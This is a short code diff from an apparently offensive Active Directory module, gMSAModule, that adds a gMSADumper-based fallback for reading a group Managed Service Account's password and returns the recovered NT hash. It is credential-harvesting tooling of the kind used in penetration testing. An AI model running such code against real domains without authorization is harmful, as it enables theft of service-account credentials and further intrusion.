+        logger.debug("Trying gMSADumper password read for %s ...", target_sam)
+        result = await self._gmsadumper_read_password(
+            session, rhost, domain, username, password,
+            ntlm_hash, target_sam,
+        )
+        if result:
+            logger.info(
+                "gMSA password read succeeded via gMSADumper for %s",
+                target_sam,
+            )
+            return result
 
         return None
+
+    # ======================================================================
+    # gMSADumper output parsers
+    # ======================================================================
 
     def _parse_gmsa_dumper_output(
         self, output: str,
@@ -576,7 +1247,7 @@ class gMSAModule(BaseModule):
                 acct = parts[0].strip().lower().rstrip("$")
                 if acct == target_lower and len(parts) >= 2:
                     nt_hash = parts[-1].strip()
-                    return {"nt_hash": nt_hash}
+                    return {"nt_hash": nt_hash, "previous_nt_hash": ""}
         return None
 
     # ======================================================================
